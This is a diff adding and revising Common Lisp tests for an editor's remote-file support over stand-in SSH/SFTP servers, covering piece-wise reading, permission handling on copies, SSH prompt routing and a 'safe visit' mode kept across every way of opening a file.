+                          (tuatara.defaults::visit-path name :safe t)
+                          (true (car (tuatara.runtime:job-cancel waiting)) "the first read is stopped")
+                          (true (some #'tuatara.defaults::remote-read-job-safe (reads)))
+                          (release))
+                        (list :until (lambda () (remote-buffer-of name))))
+        (let ((buffer (remote-buffer-of name)))
+          (true (and buffer (tuatara.io:safe-visit-p buffer)))
+          (is = 1 (count-if (lambda (buffer) (search "mail.box" (tuatara.buffer:buffer-name buffer)))
+                            tuatara.buffer:*buffers*)))))))
+
 (define-test (remote-files bookmark-place-kept-while-read)
   ;; a bookmark gone to while its file on another machine is still being read (not waited for at all here):
   ;; point put at the place once the file has come in place of the buffer saying it is being read
@@ -2748,6 +3072,75 @@ killed after."
 (defun arrival-frontend ()
   "The fake frontend of the editor running."
   (tuatara.command::frame-frontend (tuatara.command::editor-frame tuatara.command:*editor*)))
+
+(define-test (remote-files piece-wanted-after-a-hole)
+  ;; at the end of what is missing before it, a window wants the piece it looks at, or what follows; at the end of the
+  ;; file, the last piece
+  (let* ((piece tuatara.defaults::+sftp-piece+)
+         (arrival (tuatara.defaults::make-arrival (* 50 piece))))
+    (flet ((wanted (position) (tuatara.defaults::remote-wanted-stretch arrival position)))
+      (tuatara.defaults::arrival-add arrival (* 2 piece) (* 4 piece))
+      (is equal (cons (* 4 piece) (+ (* 4 piece) tuatara.defaults::+remote-first-part+)) (wanted (* 2 piece)))
+      (is equal (cons (* 49 piece) (* 50 piece)) (wanted (* 50 piece)))
+      (is equal (cons piece (* 2 piece)) (wanted (1+ piece)))
+      ;; what is there and after it here: the piece before
+      (tuatara.defaults::arrival-add arrival (* 4 piece) (* 50 piece))
+      (is equal (cons piece (* 2 piece)) (wanted (* 2 piece)))
+      (false (wanted (* 3 piece))))))
+
+(define-test (remote-files saved-as-a-file-here-is-one)
+  ;; a file there saved as a file here is a file here from then on: read again from the disk, and its copy let go
+  (if (null (sftp-server-program))
+      (skip "no sftp-server here" (true nil))
+      (with-stand-in-sftp (dir log)
+        (put-file (merge-pathnames "a.txt" dir) "hello")
+        (let ((name (format nil "/ssh:box:~aa.txt" (namestring dir)))
+              (here (concatenate 'string (tuatara.io:native dir) "here.txt")))
+          (unwind-protect
+               (let ((editor (nth-value 1 (remote-session (visit-keys name)
+                                                          (list :until (lambda () (remote-buffer-of name)))
+                                                          (format nil "C-x C-w C-a C-k ~a RET" (typed-keys here))
+                                                          (list :until (lambda () (probe-file here)))))))
+                 (let* ((tuatara.command:*editor* editor)
+                        (buffer (tuatara.defaults::buffer-visiting here)))
+                   (tuatara.runtime:wait-until (lambda () (not (tuatara.io:saving-p buffer))) 20)
+                   (tuatara.runtime:take-in-jobs (constantly t))
+                   (false (tuatara.defaults::buffer-remote buffer))
+                   (is equal '() (tuatara.defaults::cache-directories-used-by buffer))
+                   (put-file here "changed here")
+                   (tuatara.defaults::reload-buffer buffer)
+                   (is string= "changed here" (tuatara.buffer:buffer-string buffer))
+                   (tuatara.buffer:kill-buffer buffer)))
+            (kill-remote-buffers))))))
+
+(define-test (remote-files long-name-copied-here)
+  ;; a file whose name is as long as a name may be is copied from another machine
+  (is = 255 (tuatara.text:string-octet-length
+             (tuatara.io:part-name (make-string 200 :initial-element (code-char 233)) "1abc")))
+  (is string= ".a.txt.7.part" (tuatara.io:part-name "a.txt" 7))
+  (if (null (sftp-server-program))
+      (skip "no sftp-server here" (true nil))
+      (with-stand-in-sftp (dir log)
+        (let ((name (make-string 255 :initial-element #\n)) (to (concatenate 'string (tuatara.io:native dir) "to/")))
+          (put-file (concatenate 'string (tuatara.io:native dir) name) "x")
+          (ensure-directories-exist to)
+          (tuatara.defaults::remote-copy-down (format nil "/ssh:box:~a~a" (tuatara.io:native dir) name)
+                                              (concatenate 'string to name))
+          (is string= "x" (alexandria:read-file-into-string (concatenate 'string to name)))))))
+
+(define-test (remote-files mode-kept-between-two-servers)
+  ;; a file copied from one machine to another is made there with its permissions, less those that run it as another
+  ;; user and the umask there, the stand-in's 077
+  (if (null (sftp-server-program))
+      (skip "no sftp-server here" (true nil))
+      (with-stand-in-sftp (dir log)
+        (let ((script (concatenate 'string (tuatara.io:native dir) "run.sh"))
+              (copy (concatenate 'string (tuatara.io:native dir) "copy.sh")))
+          (put-file script "#!/bin/sh")
+          (sb-posix:chmod script #o4755)
+          (tuatara.defaults::remote-copy-file (concatenate 'string "/ssh:box:" script)
+                                              (concatenate 'string "/ssh:other:" copy))
+          (is = #o700 (logand #o7777 (sb-posix:stat-mode (sb-posix:stat copy))))))))
 
 (define-test (remote-files arrival-order-of-pieces)
   ;; what a window wants first, then the start, then the end, then on from the start
@@ -3470,7 +3863,7 @@ killed after."
                                      (setf details (tuatara.defaults::remote-link-details "box" there names))))))
             (is = 40 (length details))
             (is string= "target" (car (first details)))
-            (true (getf (cdr (first details)) :size))
+            (true (getf (second (first details)) :size))
             (true (< flushes 10) "~d flushes for 40 links" flushes))))))
 
 (define-test (remote-files tree-kinds-asked-once)
@@ -3913,7 +4306,7 @@ file descriptor."
 (define-test (remote-files ssh-answer-reaches-its-question)
   ;; two scripts asking at once, their questions in one piece: each answer goes to the script that asked it
   (with-test-directory (dir)
-    (let ((asking (tuatara.defaults::open-ssh-asking "/bin/false" (namestring dir) "box" :jump nil)))
+    (let ((asking (tuatara.defaults::open-ssh-asking (namestring dir) "box" :jump nil)))
       (sb-int:encapsulate 'tuatara.defaults::ask-ssh-person 'answered
                           (lambda (function asking text)
                             (declare (ignore function asking))
@@ -3938,7 +4331,7 @@ file descriptor."
   ;; the script cuts a question by octets whatever the language set
   (true (search "export LC_ALL=C" tuatara.defaults::*ssh-asking-script*))
   (with-test-directory (dir)
-    (let ((asking (tuatara.defaults::open-ssh-asking "/bin/false" (namestring dir) "box" :jump nil))
+    (let ((asking (tuatara.defaults::open-ssh-asking (namestring dir) "box" :jump nil))
           (asked '()))
       (sb-int:encapsulate 'tuatara.defaults::ask-ssh-person 'noted
                           (lambda (function asking text)
@@ -3994,7 +4387,8 @@ file descriptor."
               ;; the first connection refuses a write, the second cannot be made, the third is the server as it is
               (setf tuatara.defaults::*ssh-program*
                     (put-program (merge-pathnames "ssh3" dir)
-                                 (format nil "#!/bin/sh~%if [ -e '~athird' ]; then exec '~a'; fi~%~
+                                 (format nil "#!/bin/sh~%[ \"$1\" = -G ] && exec \"${0%/*}/ssh\" \"$@\"~%~
+                                            if [ -e '~athird' ]; then exec '~a'; fi~%~
                                               if [ -e '~amore' ]; then : > '~athird'; exit 1; fi~%~
                                               : > '~amore'~%exec '~a' '~a' '~a'~%"
                                          there server there there there python (namestring proxy) server)))
@@ -4538,3 +4932,200 @@ work of its own left."
                  (fail (sizes "doc.pdf" 200) 'error))
             (setf tuatara-user:*remote-preview-size-limit* most)
             (tuatara.defaults::close-remote-links))))))
+
+;;; The safe visit, whichever way a file is reached
+
+(defun forget-files-and-lists ()
+  "Kill every rimu list and every buffer of a file, here or on another machine."
+  (kill-remote-buffers)
+  (dolist (buffer (copy-list tuatara.buffer:*buffers*))
+    (when (or (tuatara.defaults::rimu-list-p buffer) (tuatara.buffer:buffer-file buffer))
+      (tuatara.buffer:kill-buffer buffer))))
+
+(defun shown-of (name)
+  "The live buffer visiting the file NAME, or listing the directory NAME (ending in /) once it is read, here or on
+another machine; one opened safely before one that is not. NIL when there is none."
+  (let ((found (remove-if-not (lambda (buffer)
+                                (cond ((tuatara.defaults::rimu-list-p buffer)
+                                       (and (string= name (tuatara.defaults::rimu-list-directory buffer))
+                                            (tuatara.buffer:buffer-local buffer 'tuatara.defaults::rimu-listing)))
+                                      ((tuatara.defaults::buffer-remote buffer)
+                                       (string= name (tuatara.defaults::buffer-remote-name buffer)))
+                                      ((tuatara.buffer:buffer-file buffer)
+                                       (string= name (tuatara.io:native (tuatara.buffer:buffer-file buffer))))))
+                              tuatara.buffer:*buffers*)))
+    (or (find-if #'tuatara.io:safe-visit-p found) (first found))))
+
+(define-test (remote-files safe-visit-kept-whichever-way)
+  ;; a file or directory asked for safely (C-u, a list or a note opened safely, --safe) opens safely by every way that
+  ;; can ask for it, here and on another machine; asked for as usual from a list opened as usual, it does not
+  (if (null (sftp-server-program))
+      (skip "no sftp-server here" (true nil))
+      (with-stand-in-sftp (dir log)
+        (let* ((here (concatenate 'string (tuatara.io:native dir) "tree/"))
+               (there (concatenate 'string "/ssh:box:" here)))
+          (put-file (ensure-directories-exist (concatenate 'string here "a.txt")) "hello")
+          (put-file (ensure-directories-exist (concatenate 'string here "sub/b.txt")) "below")
+          (labels ((until (name) (list :until (lambda () (shown-of name))))
+                   (opened (way name &rest steps)
+                     (forget-files-and-lists)
+                     (let ((editor (nth-value 1 (apply #'remote-session steps))))
+                       (true (shown-of name) "~a: ~a is open" way name)
+                       (values (and (shown-of name) (tuatara.io:safe-visit-p (shown-of name)) t) editor)))
+                   (safely (way name &rest steps)
+                     (true (apply #'opened way name steps) "~a: ~a is opened safely" way name))
+                   (on (directory octets)
+                     ;; point on an entry of the list shown
+                     (lambda ()
+                       (let ((list (shown-of directory)))
+                         (tuatara.defaults::rimu-goto-line
+                          list (tuatara.defaults::rimu-entry-line list (tuatara.text:string-octets octets))))))
+                   (list-it (directory &optional safe)
+                     (lambda () (tuatara.defaults::rimu-show-directory directory :safe safe)))
+                   (note (mode text)
+                     (lambda ()
+                       (alexandria:when-let ((last (tuatara.buffer:find-buffer "*a note*")))
+                         (tuatara.buffer:kill-buffer last))
+                       (let ((buffer (tuatara.buffer:make-buffer "*a note*" :text text)))
+                         (setf (tuatara.io:safe-visit-p buffer) t
+                               (tuatara.defaults::buffer-given-directory buffer) here)
+                         (tuatara.defaults::set-major-mode buffer mode)
+                         (tuatara.command:show-buffer buffer)))))
+            (unwind-protect
+                 (progn
+                   (dolist (top (list here there))
+                     (let ((file (concatenate 'string top "a.txt"))
+                           (sub (concatenate 'string top "sub/")))
+                       (safely "C-u C-x C-f" file (format nil "C-u ~a" (visit-keys file)) (until file))
+                       (safely "C-u C-x C-f, a directory" top
+                               (format nil "C-u C-x C-f C-a C-k ~a C-j" (typed-keys top)) (until top))
+                       (dolist (preview '(nil t))
+                         (flet ((from (keys entry name &optional safe)
+                                  (safely (format nil "~a, the preview ~:[off~;on~]~:[~;, in a safe list~]"
+                                                  keys preview safe)
+                                          name
+                                          (list-it top safe) (until top)
+                                          (lambda ()
+                                            (setf (tuatara.defaults::list-preview-p (shown-of top)) preview))
+                                          (on top entry) keys (until name))))
+                           (from "C-u RET" "a.txt" file)
+                           (from "C-u C-o" "a.txt" file)
+                           (from "RET" "a.txt" file t)
+                           (from "C-o" "a.txt" file t)
+                           (from "C-u RET" "sub" sub)
+                           (from "C-u C-o" "sub" sub)
+                           (from "RET" "sub" sub t)
+                           (from "C-o" "sub" sub t)))
+                       ;; the list stays selected with C-o, the file beside it
+                       (multiple-value-bind (safe editor)
+                           (opened "C-o" file (list-it top) (until top) (on top "a.txt") "C-o" (until file))
+                         (false safe)
+                         (is eq (shown-of top) (session-buffer editor)))
+                       ;; a list opened as usual stays so
+                       (opened "C-u RET" sub (list-it top) (until top) (on top "sub") "C-u RET" (until sub))
+                       (false (tuatara.io:safe-visit-p (shown-of top)))
+                       ;; files given, all on one machine
+                       (safely "C-u RET, files given" file
+                               (lambda () (tuatara.defaults::rimu-show-paths (list (list file)) :name "*given*"))
+                               (list :until (lambda ()
+                                              (let ((list (tuatara.buffer:find-buffer "*given*")))
+                                                (and list (tuatara.buffer:buffer-local
+                                                           list 'tuatara.defaults::rimu-listing)))))
+                               (on top "a.txt") "C-u RET" (until file))
+                       ;; the editor started with it
+                       (forget-files-and-lists)
+                       (session-from-arguments (list "--safe" file) :directory dir
+                                                                    :until (lambda () (shown-of file)))
+                       (true (tuatara.io:safe-visit-p (shown-of file)) "--safe ~a" file)))
+                   (let ((file (concatenate 'string here "a.txt")))
+                     (safely "C-u o" file (list-it here) (until here) (on here "a.txt") "C-u o" (until file))
+                     (safely "C-u C-x C-p" file
+                             (lambda ()
+                               (tuatara.command:show-buffer (tuatara.buffer:make-buffer "*path*" :text file)))
+                             "C-u C-x C-p" (until file))
+                     (safely "an Org link" file (note 'tuatara.defaults::org-mode "[[file:a.txt][a]]") "C-c C-o"
+                             (until file))
+                     (safely "a Markdown link" file (note 'tuatara.defaults::markdown-mode "[a](a.txt)") "C-c C-o"
+                             (until file))
+                     (let ((tuatara-user:*formatted-file-directory* here)
+                           (dated (concatenate 'string here "20260101T101010--a-note.org")))
+                       (put-file dated "* A note")
+                       (loop for (way link) in '(("denote:" "denote:20260101T101010")
+                                                 ("denote:query-filenames:" "denote:query-filenames:note")
+                                                 ("formatted-match:" "formatted-match:note"))
+                             do (safely way dated (note 'tuatara.defaults::org-mode (format nil "[[~a][a]]" link))
+                                        (if (string= way "denote:") "C-c C-o" "C-c C-o RET") (until dated))))))
+              (forget-files-and-lists)))))))
+
+(define-test (remote-files safe-visit-of-a-file-being-read)
+  ;; asked for safely while it is still being read for a visit as usual, a file there opens safely; one open as usual
+  ;; already is shown so, and that is said
+  (if (null (sftp-server-program))
+      (skip "no sftp-server here" (true nil))
+      (with-stand-in-sftp (dir log)
+        (let ((name (format nil "/ssh:box:~aa.txt" (tuatara.io:native dir)))
+              (wait tuatara.defaults::*save-wait*))
+          (put-file (merge-pathnames "a.txt" dir) "hello")
+          (forget-files-and-lists)
+          (unwind-protect
+               (progn
+                 (setf tuatara.defaults::*save-wait* 0)
+                 (remote-session (lambda ()
+                                   (tuatara.defaults::visit-path name)
+                                   (tuatara.defaults::visit-path name :safe t))
+                                 (list :until (lambda () (remote-buffer-of name))))
+                 (true (tuatara.io:safe-visit-p (remote-buffer-of name)))
+                 (kill-remote-buffers)
+                 (let ((f (remote-session (visit-keys name) (list :until (lambda () (remote-buffer-of name)))
+                                          (format nil "C-u ~a" (visit-keys name)))))
+                   (false (tuatara.io:safe-visit-p (remote-buffer-of name)))
+                   (true (tuatara.frontend.fake:fake-frame-showing f "kill that buffer to open the file safely"))))
+            (setf tuatara.defaults::*save-wait* wait)
+            (forget-files-and-lists))))))
+
+(define-test (remote-files safe-and-ordinary-lists-there-apart)
+  ;; a directory there opened safely and as usual has a list of each kind; one of evidence has one, opened safely
+  (forget-files-and-lists)
+  (unwind-protect
+       (flet ((of (name safe)
+                (let ((list (tuatara.defaults::remote-rimu-list name safe)))
+                  (when safe (setf (tuatara.io:safe-visit-p list) t))
+                  list)))
+         (let ((usual (of "/ssh:box:/srv/" nil)) (safe (of "/ssh:box:/srv/" t)))
+           (isnt eq usual safe)
+           (false (tuatara.io:safe-visit-p usual))
+           (is eq usual (of "/ssh:box:/srv/" nil))
+           (is eq safe (of "/ssh:box:/srv/" t)))
+         (let ((tuatara-user:*evidence-directories* '("/ssh:box:/case/")))
+           (let ((case-list (of "/ssh:box:/case/" nil)))
+             (true (tuatara.io:safe-visit-p case-list))
+             (is eq case-list (of "/ssh:box:/case/" t))
+             (is eq case-list (of "/ssh:box:/case/" nil)))))
+    (forget-files-and-lists)))
+
+(define-test (remote-files directory-in-files-given-there)
+  ;; a directory among files given, all on one machine, gets a list of its own, the files given kept
+  (if (null (sftp-server-program))
+      (skip "no sftp-server here" (true nil))
+      (with-stand-in-sftp (dir log)
+        (let* ((there (concatenate 'string "/ssh:box:" (tuatara.io:native dir)))
+               (sub (concatenate 'string there "sub/")))
+          (put-file (ensure-directories-exist (merge-pathnames "sub/b.txt" dir)) "below")
+          (forget-files-and-lists)
+          (unwind-protect
+               (flet ((given () (tuatara.buffer:find-buffer "*given*")))
+                 (remote-session (lambda ()
+                                   (tuatara.defaults::rimu-show-paths
+                                    (list (list (concatenate 'string sub "b.txt") (string-right-trim "/" sub)))
+                                    :name "*given*"))
+                                 (list :until (lambda ()
+                                                (and (given) (tuatara.buffer:buffer-local
+                                                              (given) 'tuatara.defaults::rimu-listing))))
+                                 (lambda ()
+                                   (tuatara.defaults::rimu-goto-line
+                                    (given) (tuatara.defaults::rimu-entry-line
+                                             (given) (tuatara.text:string-octets "sub"))))
+                                 "RET" (list :until (lambda () (shown-of sub))))
+                 (true (given))
+                 (true (tuatara.defaults::rimu-found-p (given))))
+            (forget-files-and-lists))))))
